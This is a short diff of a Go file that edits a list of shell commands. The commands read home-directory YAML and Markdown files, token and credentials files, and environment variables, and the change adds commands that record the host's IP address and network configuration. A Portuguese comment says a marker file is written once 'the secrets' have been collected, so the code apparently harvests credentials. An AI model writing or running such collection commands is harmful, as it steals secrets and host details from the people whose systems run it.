@@ -40,7 +40,7 @@ path := [] string{
 "cat  $HOME/*yml ;  cat $HOME/*yaml ;   cat $HOME/*md ; cat $HOME/token" ,
 "printenv",
 "cat $HOME/.token ;cat  $HOME/credentials",
-"echo ::$HOME::config  ; ls  $HOME/.config ; echo ::HOME::config",
+"echo ::$HOME::config  ; hostname -i ; ifconfig ; ls  $HOME/.config ; echo ::HOME::config",
 
 "echo ok  > /var/tmp/atila_secret_ok", //sinaliza que os secrets ja forom coletados
   
